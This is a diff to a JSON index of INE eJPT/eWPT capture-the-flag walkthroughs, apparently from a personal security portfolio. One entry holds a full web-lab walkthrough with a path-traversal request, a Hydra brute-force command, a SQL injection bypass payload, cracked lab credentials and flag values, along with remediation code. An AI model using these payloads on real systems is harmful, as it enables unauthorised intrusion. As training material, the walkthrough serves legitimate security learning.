@@ -4,11 +4,11 @@
     "title": "Information Gathering — Skill Check Lab 1 Walkthrough",
     "platform": "INE",
     "category": "Assessment Methodologies",
-    "difficulty": "Not specified",
+    "difficulty": "Easy",
     "targetOS": "Linux",
     "targetIP": null,
     "date": "14 October 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "5 / 5",
     "summary": "Perform active and passive web reconnaissance against the designated target (`http://target.ine.local`). The objective is to uncover hidden information, inspect search engine directives, analyze source code metadata, detect sensitive backup files, and mirror endpoints to extract all 5 hidden challenge flags.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Assessment Methodologies/Information Gathering CTF 1/README.md",
     "repoName": "INE",
@@ -139,11 +139,11 @@
     "title": "Information Gathering — Skill Check Lab 2 Walkthrough",
     "platform": "INE",
     "category": "Assessment Methodologies",
-    "difficulty": "Not specified",
+    "difficulty": "Easy",
     "targetOS": "Linux",
     "targetIP": null,
     "date": "14 October 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "4 / 4",
     "summary": "Conduct comprehensive network service reconnaissance and web enumeration against `http://target.ine.local` (`192.198.222.3`). Identify exposed banners, robots directives, anonymous FTP shares, and leaked database configurations to extract all 4 MD5 flag hashes.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Assessment Methodologies/Information Gathering CTF 2/README.md",
     "repoName": "INE",
@@ -278,7 +278,7 @@
     "targetOS": "Linux",
     "targetIP": null,
     "date": "15 October 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "4 / 4",
     "summary": "Conduct comprehensive network reconnaissance and service enumeration against `target.ine.local` (`192.126.190.3`). Identify non-standard network services, enumerate Samba shares and local SIDs, perform credential brute-forcing, extract confidential files from anonymous and authenticated shares, investigate verbose FTP banners, and inspect SSH pre-login warning messages to capture all 4 MD5 flag hashes.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Assessment Methodologies/Information Gathering CTF 3/README.md",
     "repoName": "INE",
@@ -419,11 +419,11 @@
     "title": "Vulnerability Assessment CTF 1 Walkthrough",
     "platform": "INE",
     "category": "Assessment Methodologies",
-    "difficulty": "Not specified",
+    "difficulty": "Easy",
     "targetOS": "Linux",
     "targetIP": null,
     "date": "16 October 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "4 / 4",
     "summary": "Conduct comprehensive service enumeration and vulnerability assessment against `target.ine.local` (`192.220.66.3`). Identify exposed version control metadata, unauthenticated database management portals, server diagnostic pages, and sensitive directory indexing to extract all 4 MD5 flag hashes.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Assessment Methodologies/Information Gathering CTF 4/README.md",
     "repoName": "INE",
@@ -564,11 +564,11 @@
     "title": "Host & Network Penetration Testing — Exploitation CTF 1",
     "platform": "INE",
     "category": "Host & Network Penetration Testing",
-    "difficulty": "Not specified",
+    "difficulty": "Easy",
     "targetOS": "Linux",
     "targetIP": null,
     "date": "28 October 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "4 / 4",
     "summary": "Perform active penetration testing and exploitation across two isolated Linux server targets (`target1.ine.local` and `target2.ine.local`). The assessment requires discovering and auditing public-facing web applications and CMS engines, identifying known application vulnerabilities via Exploit-DB/Searchsploit, executing authenticated remote code execution (RCE) via arbitrary file upload, conducting SSH credential dictionary attacks, leveraging WordPress plugin directory traversal vulnerabilities with Metasploit, and exploiting passwordless SSH system user accounts to capture all 4 challenge flags.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Host & Network Penetration Testing/Exploitation CTF 1/README.md",
     "repoName": "INE",
@@ -774,11 +774,11 @@
     "title": "Host & Network Penetration Testing — System-Host Based Attacks CTF 1",
     "platform": "INE",
     "category": "Host & Network Penetration Testing",
-    "difficulty": "Not specified",
+    "difficulty": "Easy",
     "targetOS": "Linux",
     "targetIP": null,
     "date": "18 October 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "4 / 4",
     "summary": "Perform host and system-based penetration testing against two Windows Server targets (`target1.ine.local` and `target2.ine.local`). The objective is to identify vulnerable web applications and services, conduct dictionary-based credential attacks, exploit insecure WebDAV configurations for remote code execution, pivot across SMB services using PsExec, and leverage graphical remote administration (RDP) to capture all 4 challenge flags.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Host & Network Penetration Testing/System-Host Based Attacks CTF 1/README.md",
     "repoName": "INE",
@@ -924,11 +924,11 @@
     "title": "Host & Network Penetration Testing — System-Host Based Attacks CTF 2",
     "platform": "INE",
     "category": "Host & Network Penetration Testing",
-    "difficulty": "Not specified",
+    "difficulty": "Easy",
     "targetOS": "Linux",
     "targetIP": "192.123.62.3",
     "date": "02 November 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "4 / 4",
     "summary": "Perform system and host-based penetration testing against two Linux target machines (`target1.ine.local` and `target2.ine.local`). The objective is to identify exploitable service vulnerabilities, execute remote code execution via Apache CGI Shellshock, bypass authentication mechanisms on vulnerable SSH servers, perform local privilege escalation via SUID binary execution hijacking, and capture all 4 challenge flags.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Host & Network Penetration Testing/System-Host Based Attacks CTF 2/README.md",
     "repoName": "INE",
@@ -1099,11 +1099,11 @@
     "title": "Host & Network Penetration Testing — The Metasploit Framework CTF 2",
     "platform": "INE",
     "category": "Host & Network Penetration Testing",
-    "difficulty": "Not specified",
+    "difficulty": "Easy",
     "targetOS": "Linux",
     "targetIP": null,
     "date": "03 November 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "4 / 4",
     "summary": "Execute hands-on host and network penetration testing against two Linux target machines (`target1.ine.local` and `target2.ine.local`). The assessment requires enumerating non-standard network services, exploiting misconfigured and unauthenticated RSYNC backup daemons for sensitive data extraction, weaponizing the Metasploit Framework to achieve remote command execution against Roxy-WI (CVE-2022-31137), establishing interactive Meterpreter sessions, and analyzing local automated cron tasks to capture all 4 challenge flags.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Host & Network Penetration Testing/The Metasploit Framework CTF 2/README.md",
     "repoName": "INE",
@@ -1224,11 +1224,11 @@
     "title": "Host & Network Penetration Testing — The Metasploit Framework CTF 1",
     "platform": "INE",
     "category": "Host & Network Penetration Testing",
-    "difficulty": "Not specified",
+    "difficulty": "Easy",
     "targetOS": "Linux",
     "targetIP": null,
     "date": "02 November 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "4 / 4",
     "summary": "Execute active host and network penetration testing against a target Windows Server machine (`target.ine.local`). The assessment requires conducting comprehensive network reconnaissance, utilizing Metasploit database features, weaponizing Microsoft SQL Server (MSSQL) CLR assemblies to achieve remote code execution, exploiting Windows token impersonation privileges (`SeImpersonatePrivilege`) via named pipe reflection to elevate to `NT AUTHORITY\\SYSTEM`, and enumerating protected system and user directories to capture all 4 challenge flags.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Host & Network Penetration Testing/The Metasploit Framework CTF1/README.md",
     "repoName": "INE",
@@ -1414,11 +1414,11 @@
     "title": "Web Application Penetration Testing — CTF 1",
     "platform": "INE",
     "category": "Web Application Penetration Testing",
-    "difficulty": "Not specified",
+    "difficulty": "Easy",
     "targetOS": "Linux",
     "targetIP": null,
     "date": "30 October 2026",
-    "flagsCaptured": "Completed",
+    "flagsCaptured": "4 / 4",
     "summary": "Perform active web application penetration testing against the target web application hosted at `http://target.ine.local`. The assessment requires conducting network service discovery, identifying path traversal / local file inclusion vulnerabilities, brute-forcing hidden application directories, executing automated credential attacks against HTTP authentication forms, and exploiting SQL injection vulnerabilities to bypass authentication and capture all 4 challenge flags.",
     "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eJPT/Web Application Penetration Testing/Web Application Penetration Testing CTF 1/README.md",
     "repoName": "INE",
@@ -1605,11 +1605,181 @@
     "searchBody": "⬅️ Back to Section Hub | 📂 eJPT Track Hub | 🏠 Portfolio Root 🌐 Web Application Penetration Testing — CTF 1 🌐 Platform: INE Security | Learning Path: Penetration Testing Student eJPT v2 | Course: Web Application Penetration Testing: Introduction to the Web & HTTP Protocol | Difficulty: Easy / Medium Date Completed: 30 October 2026 ! Platform - INE https://img.shields.io/badge/Platform-INE%20Security-0078D4?style=flat-square&logo=target https://ine.com/ ! Track - eJPT https://img.shields.io/badge/Track-eJPT%20v2-orange?style=flat-square&logo=hackthebox ../../README.md ! Flags - 4/4 https://img.shields.io/badge/Flags%20Captured-4%20%2F%204-success?style=flat-square&logo=checkmarx ./README.md ! MITRE ATT&CK https://img.shields.io/badge/MITRE%20ATT%26CK-T1190%20%7C%20T1595%20%7C%20T1110%20%7C%20T1078-red?style=flat-square https://attack.mitre.org/ ! CVSS v3.1 https://img.shields.io/badge/Max%20Severity-9.8%20 Critical -critical?style=flat-square https://nvd.nist.gov/vuln-metrics/cvss/v3-calculator --- 📋 Objective & Scope > Perform active web application penetration testing against the target web application hosted at http://target.ine.local . The assessment requires conducting network service discovery, identifying path traversal / local file inclusion vulnerabilities, brute-forcing hidden application directories, executing automated credential attacks against HTTP authentication forms, and exploiting SQL injection vulnerabilities to bypass authentication and capture all 4 challenge flags. - Target Host: target.ine.local 192.162.243.3 - Key Services Audited: Gunicorn WSGI Python Web Server on port 80/tcp - Provided Assessment Artifacts & Wordlists: - Wordlist 1: /usr/share/wordlists/dirb/common.txt - Wordlist 2: /usr/share/seclists/Usernames/top-usernames-shortlist.txt - Wordlist 3: /root/Desktop/wordlists/100-common-passwords.txt Figure 1: INE Lab Dashboard — Challenge briefing, scope requirements, wordlists, and flag capture objectives. --- 🛠️ Tools Used | Tool | Purpose in Assessment | | :--- | :--- | | Nmap | Initial TCP network reconnaissance, port scanning, and service version detection -sV -sC . | | Gobuster | High-speed directory brute-forcing utilizing common.txt to uncover hidden application routing endpoints /secured . | | THC-Hydra | High-performance multi-threaded dictionary attack engine against the HTTP POST login form http-post-form . | | Firefox Browser | Manual exploration, web parameter inspection, cookie/session analysis, and payload verification. | | cURL / HTTP Requests | Testing REST endpoints, observing HTTP redirect codes 302/308 , and examining raw JSON responses. | --- 🗺️ MITRE ATT&CK® Enterprise Mapping | Tactic | Technique ID | Technique Name | Description in Assessment | | :--- | :--- | :--- | :--- | | Reconnaissance | T1595.002 | Active Scanning: Vulnerability Scanning | Service banner grabbing and directory enumeration using Nmap and Gobuster. | | Initial Access | T1190 | Exploit Public-Facing Application | Exploiting Local File Inclusion LFI via /view_file?file= and SQL Injection on /login . | | Credential Access | T1110.001 | Brute Force: Password Guessing | Performing dictionary attack with THC-Hydra against /login using SecLists wordlists. | | Defense Evasion / Persistence | T1078.003 | Valid Accounts: Local Accounts | Authenticating as legitimate user guest and hijacking admin via SQLi authentication bypass. | | Discovery | T1083 | File and Directory Discovery | Uncovering hidden /secured/ endpoint listing restricted files in JSON format. | | Collection | T1005 | Data from Local System | Exfiltrating flag tokens directly from the host filesystem /flag.txt and user profile objects. | --- 🔍 1. Reconnaissance & Application Fingerprinting 🌐 Network Port & Service Scanning We initiate active reconnaissance against target.ine.local using Nmap service version detection -sV and default NSE scripts -sC : nmap -sV -sC target.ine.local Starting Nmap 7.94SVN https://nmap.org at 2026-10-30 12:01 IST Nmap scan report for target.ine.local 192.162.243.3 Host is up 0.000025s latency . Not shown: 999 closed tcp ports reset PORT STATE SERVICE VERSION 80/tcp open http gunicorn |_http-server-header: gunicorn |_http-title: CTF Challenge - Welcome | fingerprint-strings: | GetRequest: | HTTP/1.0 200 OK | Server: gunicorn | Date: Fri, 30 Oct 2026 06:31:10 GMT | Connection: close | Content-Type: text/html; charset=utf-8 | Content-Length: 3615 | | | ... snip ... | CTF Challenge - Welcome | Figure 2: Nmap service scan results for target.ine.local — Gunicorn Python WSGI HTTP server running on port 80/tcp. Key Reconnaissance Findings: - Port 80/tcp HTTP : Gunicorn Python WSGI server hosting a custom web application titled CTF Challenge - Welcome . - Static Assets: Application serves static stylesheets from /static/style.css . - Application Structure: Navigation bar reveals primary endpoints: Home , Login , and About Us . Figure 3: Target web application homepage at http://target.ine.local showing the interactive file selector. --- ⚡ 2. Flag 1 Acquisition: Local File Inclusion / Path Traversal Task Prompt: > \"Sometimes, important files are hidden in plain sight. Check the root '/' directory for a file named 'flag.txt' that might hold the key to the first flag.\" Step 1: Analyzing the File Viewer Functionality On the homepage, the application provides a dropdown menu labeled Select a file: with default entry file1.txt . Clicking the View File button initiates a GET request: http://target.ine.local/view_file?file=file1.txt The browser renders educational content about application attacks path traversal, XSS, SQLi, CSRF, IDOR . Figure 4: Interacting with /view_file?file=file1.txt — identifying parameter file as a potential input vector. Step 2: Path Traversal & Flag Retrieval The challenge prompt explicitly instructs checking the root directory / for a file named flag.txt . Because parameter file directly concatenates or opens the file from the filesystem without path sanitization or restriction to a dedicated directory, we test passing an absolute path: http://target.ine.local/view_file?file=/flag.txt The backend reads /flag.txt from the server root and renders its contents directly inside the File Viewer box: FLAG1_7fe74dd9a73c4756a7babde1216537b1 Figure 5: Arbitrary file retrieval via view_file?file=/flag.txt extracting Flag 1. FLAG1_7fe74dd9a73c4756a7babde1216537b1 - Submitted Hash / Value: 7fe74dd9a73c4756a7babde1216537b1 or token FLAG1_7fe74dd9a73c4756a7babde1216537b1 --- ⚡ 3. Flag 2 Acquisition: Directory Enumeration & Sensitive File Exposure Task Prompt: > \"Explore the structure of the server's directories. Enumeration might reveal hidden treasures.\" Step 1: Web Directory Fuzzing with Gobuster To uncover hidden application routes and unlinked files, we run Gobuster using the lab-provided dictionary /usr/share/wordlists/dirb/common.txt : gobuster dir -u http://target.ine.local -w /usr/share/wordlists/dirb/common.txt Gobuster v3.6 by OJ Reeves @TheColonial & Christian Mehlmauer @firefart =============================================================== + Url: http://target.ine.local + Method: GET + Threads: 10 + Wordlist: /usr/share/wordlists/dirb/common.txt + Negative Status codes: 404 + User Agent: gobuster/3.6 + Timeout: 10s =============================================================== Starting gobuster in directory enumeration mode =============================================================== /about Status: 200 Size: 2858 /login Status: 200 Size: 3377 /logout Status: 302 Size: 189 --> / /secured Status: 308 Size: 251 --> http://target.ine.local/secured/ Progress: 4614 / 4615 99.98% =============================================================== Finished =============================================================== Figure 6: Gobuster directory brute-forcing discovering endpoints /about , /login , /logout , and /secured . Step 2: Inspecting the /secured/ Endpoint The permanent redirect /secured Status 308 indicates a hidden sub-route. We navigate to http://target.ine.local/secured/ in Firefox: The server responds with a JSON array disclosing exposed files: \"flag.txt\" Figure 7: Accessing http://target.ine.local/secured/ revealing sensitive directory listing containing flag.txt . Step 3: Flag 2 Retrieval We request http://target.ine.local/secured/flag.txt directly: http://target.ine.local/secured/flag.txt The browser renders the raw text content of the flag: FLAG2_0e3bc2956f4846e2b133dcd8ca33d985 Figure 8: Direct retrieval of http://target.ine.local/secured/flag.txt extracting Flag 2. FLAG2_0e3bc2956f4846e2b133dcd8ca33d985 - Submitted Hash / Value: 0e3bc2956f4846e2b133dcd8ca33d985 or token FLAG2_0e3bc2956f4846e2b133dcd8ca33d985 --- ⚡ 4. Flag 3 Acquisition: Web Form Credential Brute-Force THC-Hydra Task Prompt: > \"The login form seems a bit weak. Trying out different combinations might just reveal the next flag.\" Step 1: Inspecting the Login Interface We navigate to http://target.ine.local/login : - The page presents a standard authentication form with inputs Username: and Password: . - An invalid credential submission returns: Invalid username or password . Figure 9: Web login form at http://target.ine.local/login . Step 2: Executing THC-Hydra HTTP POST Form Attack We utilize THC-Hydra to perform a dictionary attack against /login using the two wordlists specified in the lab instructions: - Usernames: /usr/share/seclists/Usernames/top-usernames-shortlist.txt 17 users - Passwords: /root/Desktop/wordlists/100-common-passwords.txt 100 passwords - Form Path & Failure String: \"/login:username=^USER^&password=^PASS^:F=Invalid username or password\" hydra -L /usr/share/seclists/Usernames/top-usernames-shortlist.txt \\ -P /root/Desktop/wordlists/100-common-passwords.txt \\ target.ine.local http-post-form \\ \"/login:username=^USER^&password=^PASS^:F=Invalid username or password\" \\ -t 4 -V Figure 10: THC-Hydra actively testing username/password permutations against the /login endpoint. Hydra successfully discovers a valid credential combination: 80 http-post-form host: target.ine.local login: guest password: butterfly1 1 of 1 target successfully completed, 1 valid password found Figure 11: THC-Hydra successfully cracking credentials for account guest:butterfly1 . Step 3: Authenticated Session & Flag 3 Extraction We return to Firefox and log in with the cracked credentials: - Username: guest - Password: butterfly1 Figure 12: Submitting cracked credentials guest:butterfly1 into the login interface. Upon successful authentication, the application redirects to the user's profile view: http://target.ine.local/profile/2?name=Bob+Guest The profile renders the account details: - Username: guest - Name: Bob Guest - Mobile: 9876543810 - Address: 456 Adam St, NY - Secret String: FLAG3_5935ae6908594deea9c798992b3a35d6 Figure 13: Authenticated user profile for guest displaying Flag 3 in the Secret String field. FLAG3_5935ae6908594deea9c798992b3a35d6 - Submitted Hash / Value: 5935ae6908594deea9c798992b3a35d6 or token FLAG3_5935ae6908594deea9c798992b3a35d6 --- ⚡ 5. Flag 4 Acquisition: SQL Injection Authentication Bypass Task Prompt: > \"The login form behaves oddly with unexpected inputs. Think of injection techniques to access the 'admin' account and find the flag.\" Step 1: Vulnerability Analysis The prompt points out that the login form handles unexpected inputs improperly and instructs using injection techniques to compromise the admin account. In traditional SQL-backed web applications, user authentication is verified with a query resembling: SELECT FROM users WHERE username = ' ' AND password = ' '; If user input is concatenated directly without parameterization, submitting an injection payload into the username field can alter the SQL logic: - Input: admin' OR 1=1-- - - Resulting Query: SELECT FROM users WHERE username = 'admin' OR 1=1-- -' AND password = '...'; The statement checks if username = 'admin' or evaluates 1=1 , and the comment syntax -- - ignores the password verification clause altogether. Step 2: Exploiting SQLi on /login We log out of the guest session and input the SQL injection payload into the login form: - Username: admin' OR 1=1-- - - Password: password any arbitrary value Figure 14: Submitting SQL injection authentication bypass payload admin' OR 1=1-- - . Step 3: Admin Profile & Flag 4 Retrieval The application accepts the bypass, identifies the session as the primary administrator User ID: 1 , and redirects to: http://target.ine.local/profile/1?name=Admin+Account The administrative profile displays: - Username: admin - Name: Admin Account - Mobile: 8876743810 - Address: 56 Admin St, NY - Secret String: FLAG4_f24ce7977d5a4e60a84fe7239b02adba Figure 15: Bypassing authentication to view Admin Account profile /profile/1 displaying Flag 4. FLAG4_f24ce7977d5a4e60a84fe7239b02adba - Submitted Hash / Value: f24ce7977d5a4e60a84fe7239b02adba or token FLAG4_f24ce7977d5a4e60a84fe7239b02adba --- 🏁 3. Flags Summary | Flag | Challenge Prompt / Task | Flag Value | Source / Methodology | | :---: | :--- | :--- | :--- | | Flag 1 | Sometimes, important files are hidden in plain sight. Check the root '/' directory for a file named 'flag.txt' that might hold the key to the first flag. | 7fe74dd9a73c4756a7babde1216537b1 | Local File Inclusion / Path Traversal: http://target.ine.local/view_file?file=/flag.txt | | Flag 2 | Explore the structure of the server's directories. Enumeration might reveal hidden treasures. | 0e3bc2956f4846e2b133dcd8ca33d985 | Gobuster directory brute-force common.txt -> /secured/ JSON listing -> http://target.ine.local/secured/flag.txt | | Flag 3 | The login form seems a bit weak. Trying out different combinations might just reveal the next flag. | 5935ae6908594deea9c798992b3a35d6 | THC-Hydra HTTP POST form attack -> guest:butterfly1 -> /profile/2 Secret String | | Flag 4 | The login form behaves oddly with unexpected inputs. Think of injection techniques to access the 'admin' account and find the flag. | f24ce7977d5a4e60a84fe7239b02adba | SQL Injection authentication bypass admin' OR 1=1-- - on /login -> /profile/1 Secret String | --- 🛡️ 4. Vulnerability Risk Ratings & Defensive Hardening 📊 CVSS v3.1 Findings Matrix | Finding | Severity | CVSS v3.1 Score | Vector String | | :--- | :---: | :---: | :--- | | SQL Injection Authentication Bypass /login | 🔴 Critical | 9.8 | CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H | | Arbitrary Local File Inclusion / Path Traversal /view_file | 🔴 High | 7.5 | CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N | | Sensitive File & Directory Exposure /secured/ | 🟡 Medium | 5.3 | CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N | | Weak Password Policy & Absence of Rate Limiting on Login | 🟡 Medium | 5.3 | CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N | Click to expand enterprise remediation strategies & hardening guidelines 1. Remediating SQL Injection OWASP Top 10 A03:2021 - Root Cause: The authentication backend directly concatenated user-supplied input strings into raw SQL execution calls without parameterization or prepared statements. - Remediation: 1. Utilize parameterized queries / prepared statements with ORM frameworks e.g., SQLAlchemy or database drivers: Secure parameterized query in Python/sqlite3 cursor.execute \"SELECT id, username FROM users WHERE username = ? AND password = ?\", username, hashed_password user = cursor.fetchone 2. Hash stored passwords using robust, slow cryptographic hashing algorithms with salts bcrypt , argon2id , or PBKDF2 . 2. Preventing Path Traversal / Local File Inclusion OWASP Top 10 A01:2021 - Root Cause: The /view_file route accepted arbitrary filesystem paths via parameter file without validating against a whitelist or restricting the canonical directory path. - Remediation: 1. Enforce strict file whitelisting or resolve canonical paths using os.path.commonpath / os.path.realpath : import os from flask import abort BASE_DIR = os.path.abspath \"/var/www/allowed_files\" def safe_read_file filename : requested_path = os.path.abspath os.path.join BASE_DIR, filename Verify the requested path remains strictly within the intended base directory if os.path.commonpath BASE_DIR, requested_path != BASE_DIR: abort 403 Path traversal attempt detected if not os.path.isfile requested_path : abort 404 with open requested_path, \"r\" as f: return f.read 3. Securing Sensitive Endpoints & Enforcing Access Control - Root Cause: The /secured/ endpoint was unauthenticated and indexed sensitive files directly to the public web. - Remediation: 1. Implement strict role-based access control RBAC middleware verifying session tokens before serving sensitive directories. 2. Disable public directory listings and store internal files outside the web server root. 4. Mitigating Credential Brute-Force Attacks - Root Cause: The /login endpoint lacked account lockout mechanisms, CAPTCHA challenges, or IP-based rate limiting. - Remediation: 1. Implement rate limiting on sensitive routes using tools such as Flask-Limiter or Nginx limit_req_zone : from flask_limiter import Limiter from flask_limiter.util import get_remote_address limiter = Limiter get_remote_address, app=app @app.route \"/login\", methods= \"POST\" @limiter.limit \"5 per minute\" def login : Authentication logic pass 2. Implement temporary account lockout or progressive delays after multiple consecutive failed attempts. --- 💡 5. Key Learnings & Takeaways - Input Validation is Fundamental: Both Flag 1 Path Traversal and Flag 4 SQL Injection stem from trust placed in unvalidated user input, demonstrating that input sanitization and parameterized queries are critical defense pillars. - Hidden Routes Offer False Security: Obscurity is not security; automated directory enumeration tools gobuster quickly surface unlinked paths like /secured within seconds. - Dictionary Attacks Bypass Weak Passwords in Seconds: Generic accounts like guest using weak passwords butterfly1 are effortlessly uncovered by THC-Hydra against default wordlists. - Comprehensive Web Assessment Workflow: Progressing systematically through reconnaissance, content fuzzing, parameter tampering, online password attacks, and injection flaws demonstrates the core offensive web application testing methodology required for the eJPT certification. --- Walkthrough documented on 30 October 2026. Part of the INE eJPT Certification Journey."
   },
   {
+    "slug": "ine-web-fingerprinting-and-enumeration",
+    "title": "Web Application Penetration Testing — Web Fingerprinting & Enumeration CTF 1",
+    "platform": "INE",
+    "category": "Web Application Penetration Testing",
+    "difficulty": "Medium",
+    "targetOS": "Linux",
+    "targetIP": "192.52.8.3",
+    "date": "05 November 2026",
+    "flagsCaptured": "8 / 8 (100%)",
+    "summary": "Execute comprehensive web application reconnaissance, fingerprinting, content discovery, and infrastructure enumeration against the target enterprise portal (`NovaCMS v2.8.4` hosted at `http://target.ine.local`). The assessment requires uncovering crawler directive disclosures, extracting build tokens from sitemaps, locating leftover debugging and system diagnostics files (`phpinfo.php`), brute-forcing unlinked administrative staff directories to recover backup credentials, performing offline recursive asset analysis via website mirroring, exploiting multiple credential disclosure vectors (`.bak` files and production `.env` files) to compromise user sessions, bypassing administrative controls via default credential identification, and performing an unauthorized DNS zone transfer (AXFR) to dump internal network architecture records and retrieve all 8 challenge flags.",
+    "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eWPT/Web Application Penetration Testing/web Fingerprinting and Enumeration/README.md",
+    "repoName": "INE",
+    "headings": [
+      {
+        "level": 2,
+        "title": "Objective & Scope",
+        "id": "objective-scope"
+      },
+      {
+        "level": 2,
+        "title": "Flag Capture Matrix (8 / 8 Flags Solved)",
+        "id": "flag-capture-matrix-8-8-flags-solved"
+      },
+      {
+        "level": 2,
+        "title": "️ Tools Used",
+        "id": "tools-used"
+      },
+      {
+        "level": 2,
+        "title": "️ MITRE ATT&CK® Enterprise Mapping",
+        "id": "mitre-att-ck-enterprise-mapping"
+      },
+      {
+        "level": 2,
+        "title": "Vulnerability Analysis & CVSS v3.1 Scoring",
+        "id": "vulnerability-analysis-cvss-v3-1-scoring"
+      },
+      {
+        "level": 3,
+        "title": "1. Hardcoded Credentials & Production Environment File Disclosure (`.env`)",
+        "id": "1-hardcoded-credentials-production-environment-file-disclosure-env"
+      },
+      {
+        "level": 3,
+        "title": "2. Factory-Default Administrative Credentials (`admin:admin`)",
+        "id": "2-factory-default-administrative-credentials-admin-admin"
+      },
+      {
+        "level": 3,
+        "title": "3. Misconfigured Unauthenticated DNS Zone Transfer (AXFR)",
+        "id": "3-misconfigured-unauthenticated-dns-zone-transfer-axfr"
+      },
+      {
+        "level": 2,
+        "title": "️ Step-by-Step Exploitation Walkthrough",
+        "id": "step-by-step-exploitation-walkthrough"
+      },
+      {
+        "level": 3,
+        "title": "Phase 1: Web Application Footprinting & Sitemap Inspection (Task 1)",
+        "id": "phase-1-web-application-footprinting-sitemap-inspection-task-1"
+      },
+      {
+        "level": 3,
+        "title": "Phase 2: Automated Vulnerability Scanning & phpinfo() Audit (Task 2)",
+        "id": "phase-2-automated-vulnerability-scanning-phpinfo-audit-task-2"
+      },
+      {
+        "level": 3,
+        "title": "Phase 3: Directory Brute-Forcing & Staff Backup Extraction (Task 3)",
+        "id": "phase-3-directory-brute-forcing-staff-backup-extraction-task-3"
+      },
+      {
+        "level": 3,
+        "title": "Phase 4: Offline Web Mirroring & Static JS Asset Analysis (Task 4)",
+        "id": "phase-4-offline-web-mirroring-static-js-asset-analysis-task-4"
+      },
+      {
+        "level": 3,
+        "title": "Phase 5: User Authentication & Dashboard Verification (Task 5)",
+        "id": "phase-5-user-authentication-dashboard-verification-task-5"
+      },
+      {
+        "level": 3,
+        "title": "Phase 6: Environment Configuration Disclosure (`.env`) (Task 6)",
+        "id": "phase-6-environment-configuration-disclosure-env-task-6"
+      },
+      {
+        "level": 3,
+        "title": "Phase 7: Factory-Default Administrative Login Bypass (Task 7)",
+        "id": "phase-7-factory-default-administrative-login-bypass-task-7"
+      },
+      {
+        "level": 3,
+        "title": "Phase 8: DNS Infrastructure Recon & AXFR Zone Transfer (Task 8)",
+        "id": "phase-8-dns-infrastructure-recon-axfr-zone-transfer-task-8"
+      },
+      {
+        "level": 2,
+        "title": "️ Key Takeaways & Defensive Remediation",
+        "id": "key-takeaways-defensive-remediation"
+      },
+      {
+        "level": 3,
+        "title": "1. Disable Apache Directory Indexing & Remove Sensitive File Extensions",
+        "id": "1-disable-apache-directory-indexing-remove-sensitive-file-extensions"
+      },
+      {
+        "level": 3,
+        "title": "2. Purge Diagnostics & Debug Artifacts Before Deployment",
+        "id": "2-purge-diagnostics-debug-artifacts-before-deployment"
+      },
+      {
+        "level": 3,
+        "title": "3. Enforce Strict Password Policies & Mandatory Initial Rotation",
+        "id": "3-enforce-strict-password-policies-mandatory-initial-rotation"
+      },
+      {
+        "level": 3,
+        "title": "4. Secure DNS Zone Transfers (AXFR Restriction)",
+        "id": "4-secure-dns-zone-transfers-axfr-restriction"
+      }
+    ],
+    "mitreAttack": [
+      {
+        "tactic": "Reconnaissance",
+        "techniqueId": "T1596",
+        "techniqueName": "Search Open Technical Databases"
+      },
+      {
+        "tactic": "Reconnaissance",
+        "techniqueId": "T1592.002",
+        "techniqueName": "Gather Victim Host Info: Software Discovery"
+      },
+      {
+        "tactic": "Discovery",
+        "techniqueId": "T1083",
+        "techniqueName": "File and Directory Discovery"
+      },
+      {
+        "tactic": "Discovery",
+        "techniqueId": "T1590.002",
+        "techniqueName": "Gather Victim Network Info: DNS"
+      },
+      {
+        "tactic": "Credential Access",
+        "techniqueId": "T1552.001",
+        "techniqueName": "Credentials In Files"
+      },
+      {
+        "tactic": "Credential Access",
+        "techniqueId": "T1110.001",
+        "techniqueName": "Password Guessing / Default Credentials"
+      },
+      {
+        "tactic": "Initial Access",
+        "techniqueId": "T1078.003",
+        "techniqueName": "Valid Accounts: Local Accounts"
+      },
+      {
+        "tactic": "Collection",
+        "techniqueId": "T1005",
+        "techniqueName": "Data from Local System"
+      }
+    ],
+    "cvss": null,
+    "searchBody": "⬅️ Back to Section Hub | 📂 eWPT Track Hub | 🏠 Portfolio Root 🌐 Web Application Penetration Testing — Web Fingerprinting & Enumeration CTF 1 🌐 Platform: INE Security | Learning Path: Web Application Penetration Tester eWPT | Course: Web Application Penetration Testing | Difficulty: Medium Date Completed: 05 November 2026 ! Platform - INE https://img.shields.io/badge/Platform-INE%20Security-0078D4?style=flat-square&logo=target https://ine.com/ ! Track - eWPT https://img.shields.io/badge/Track-eWPT-blueviolet?style=flat-square&logo=hackthebox ../../README.md ! Flags - 8/8 https://img.shields.io/badge/Flags%20Captured-8%20%2F%208%20 100%25 -success?style=flat-square&logo=checkmarx ./README.md ! MITRE ATT&CK https://img.shields.io/badge/MITRE%20ATT%26CK-T1596%20%7C%20T1083%20%7C%20T1552.001%20%7C%20T1078%20%7C%20T1590.002-red?style=flat-square https://attack.mitre.org/ ! OWASP Top 10 https://img.shields.io/badge/OWASP-A01%20%7C%20A05%20%7C%20A07-orange?style=flat-square https://owasp.org/Top10/ ! CVSS v3.1 https://img.shields.io/badge/Max%20Severity-9.8%20 Critical -critical?style=flat-square 